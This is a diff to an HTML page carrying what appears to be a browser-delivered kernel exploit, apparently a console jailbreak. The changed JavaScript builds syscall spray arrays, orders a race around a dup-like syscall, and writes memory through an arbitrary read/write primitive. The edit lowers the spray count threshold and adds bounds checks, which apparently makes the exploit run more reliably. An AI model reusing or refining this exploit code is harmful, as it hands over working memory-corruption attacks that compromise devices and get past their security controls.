@@ -1,5 +1,5 @@
 <!doctype html>
-<html lang="fr" manifest="cache.appcache?rev=20261226-ui6">
+<html lang="fr" manifest="cache.appcache?rev=20261228-ui7">
 <head>
 <!-- © THE GAMING MASTER (THE GAMING MASTER). All rights reserved. -->
 <meta charset="utf-8">
@@ -1405,14 +1405,14 @@ function run(){
                       fillAdd++; fillLast=fsfd;
                       if(fsfd>=127n) break;
                     }
-                    if(fillAbort || sprayCalls.length<115){ plog("X1408S-ABORT","fill last=0x"+fillLast.toString(16)+" n="+sprayCalls.length); return; }
+                    if(fillAbort || sprayCalls.length<48){ plog("X1408S-ABORT","fill last=0x"+fillLast.toString(16)+" n="+sprayCalls.length); return; }
                     var delayC=0;
                     var preCalls=sprayCalls.slice(0,1);
                     var raceCalls=[];
-                    for(var dm=1; dm<18; dm++) raceCalls.push(sprayCalls[dm]);
+                    for(var dm=1; dm<18 && dm<sprayCalls.length; dm++) raceCalls.push(sprayCalls[dm]);
                     for(var sc=0; sc<0; sc++) raceCalls.push({num:41,args:[fd398]});
                     raceCalls.push({num:41,args:[fd398],save:rig2.F+0x08n});
-                    for(var sw=18; sw<115; sw++) raceCalls.push(sprayCalls[sw]);
+                    for(var sw=18; sw<115 && sw<sprayCalls.length; sw++) raceCalls.push(sprayCalls[sw]);
                     var TS=PAD+0xf00n;
                     RW.write64(TS,0n); RW.write64(TS+8n,1000000n);
                     var postCalls=[];
